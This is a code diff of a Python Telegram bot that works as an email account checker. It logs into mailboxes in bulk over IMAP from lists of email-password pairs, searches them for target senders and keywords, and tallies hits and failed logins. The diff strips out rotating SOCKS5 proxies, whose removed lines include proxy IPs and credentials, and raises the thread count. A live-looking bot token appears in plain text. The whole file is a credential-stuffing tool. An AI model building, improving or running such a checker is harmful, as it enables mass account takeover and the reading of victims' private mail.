@@ -6,14 +6,9 @@ import io
 import time
 import asyncio
 import logging
-import random
-import socks
-import socket
-import ssl
 from email.header import decode_header
 from email.utils import parseaddr
 from concurrent.futures import ThreadPoolExecutor
-from collections import defaultdict
 
 from aiogram import Bot, Dispatcher, types, F
 from aiogram.filters import Command
@@ -30,43 +25,8 @@ except ImportError:
     except ImportError:
         PDF_OK = False
 
+# DEIN TOKEN
 BOT_TOKEN = "9147312369:AAFwxL_BH0CTbot96pyhQfuARYPWZAuExoE"
-
-# Proxys als Tupel: (Typ, IP, Port, Auth, User, Pass
-PROXIES = [
-    (socks.SOCKS5, "45.38.107.97", 6014, True, "nimrboiy", "etgx3yd5aq2t"),
-    (socks.SOCKS5, "198.23.243.226", 6361, True, "nimrboiy", "etgx3yd5aq2t"),
-    (socks.SOCKS5, "38.154.185.97", 6370, True, "nimrboiy", "etgx3yd5aq2t"),
-    (socks.SOCKS5, "191.96.254.138", 6185, True, "nimrboiy", "etgx3yd5aq2t"),
-    (socks.SOCKS5, "198.46.161.42", 5092, True, "nimrboiy", "etgx3yd5aq2t"),
-    (socks.SOCKS5, "64.137.10.153", 5803, True, "nimrboiy", "etgx3yd5aq2t"),
-    (socks.SOCKS5, "104.164.49.38", 7693, True, "nimrboiy", "etgx3yd5aq2t"),
-    (socks.SOCKS5, "23.26.71.145", 5628, True, "nimrboiy", "etgx3yd5aq2t"),
-    (socks.SOCKS5, "104.239.107.47", 5699, True, "nimrboiy", "etgx3yd5aq2t"),
-    (socks.SOCKS5, "23.27.208.120", 5830, True, "nimrboiy", "etgx3yd5aq2t"),
-]
-
-class ProxiedIMAP4_SSL(imaplib.IMAP4_SSL):
-    def __init__(self, host='', port=imaplib.IMAP4_SSL_PORT, *, proxy=None, timeout=None):
-        self.proxy = proxy
-        super().__init__(host, port, timeout=timeout)
-
-    def _create_socket(self, timeout):
-        if self.proxy:
-            try:
-                return socks.create_connection(
-                    (self.host, self.port),
-                    timeout=timeout or 10,
-                    proxy_type=self.proxy[0],
-                    proxy_addr=self.proxy[1],
-                    proxy_port=self.proxy[2],
-                    proxy_username=self.proxy[4],
-                    proxy_password=self.proxy[5]
-                )
-            except Exception as e:
-                # Wenn Proxy fehlschlägt, werfe Fehler (wird in check_account gefangen)
-                raise Exception(f"Proxy Error: {e}")
-        return socket.create_connection((self.host, self.port), timeout=timeout)
 
 bot = Bot(token=BOT_TOKEN)
 dp = Dispatcher()
@@ -81,7 +41,6 @@ HITS_MEM = []
 BAD_LOGIN_MEM = []
 NO_EBON_MEM = []
 STOP_EVENT = asyncio.Event()
-
 USER_STATE = {}
 
 def get_imap_server(e):
@@ -249,7 +208,7 @@ def search_uids_by_target(imap, target, checker_type):
             continue
     return list(found)
 
-def check_account(e, p, target, checker_type, keywords, proxy):
+def check_account(e, p, target, checker_type, keywords):
     if STOP_EVENT.is_set():
         return e, False, None, "STOPPED"
 
@@ -258,11 +217,7 @@ def check_account(e, p, target, checker_type, keywords, proxy):
         return e, False, None, "UNSUPPORTED"
 
     try:
-        # Versuche mit Proxy
-        if proxy:
-            imap = ProxiedIMAP4_SSL(server, proxy=proxy, timeout=15)
-        else:
-            imap = imaplib.IMAP4_SSL(server, timeout=15)
+        imap = imaplib.IMAP4_SSL(server, timeout=15)
     except Exception:
         return e, False, None, "CONNECT"
 
@@ -349,12 +304,12 @@ def check_account(e, p, target, checker_type, keywords, proxy):
             pass
         return e, False, None, "ERR"
 
-def worker(e, p, target, checker_type, keywords, proxy):
+def worker(e, p, target, checker_type, keywords):
     if STOP_EVENT.is_set():
         return
 
     try:
-        _em, hit, data, err = check_account(e, p, target, checker_type, keywords, proxy)
+        _em, hit, data, err = check_account(e, p, target, checker_type, keywords)
     except Exception:
         STATE["checked"] += 1
         STATE["connect_err"] += 1
@@ -452,14 +407,15 @@ async def run_checker(chat_id: int, accounts: list, target: str, checker_type: s
 
     loop = asyncio.get_running_loop()
     
-    with ThreadPoolExecutor(max_workers=30) as pool:
-        chunk_size = 30
+    # 35 THREADS
+    with ThreadPoolExecutor(max_workers=35) as pool:
+        chunk_size = 35
         for i in range(0, len(accounts), chunk_size):
             if STOP_EVENT.is_set():
                 break
                 
             chunk = accounts[i:i + chunk_size]
-            tasks = [loop.run_in_executor(pool, worker, e, p, target, checker_type, keywords, random.choice(PROXIES)) for e, p in chunk]
+            tasks = [loop.run_in_executor(pool, worker, e, p, target, checker_type, keywords) for e, p in chunk]
             await asyncio.gather(*tasks)
 
     STATE["running"] = False
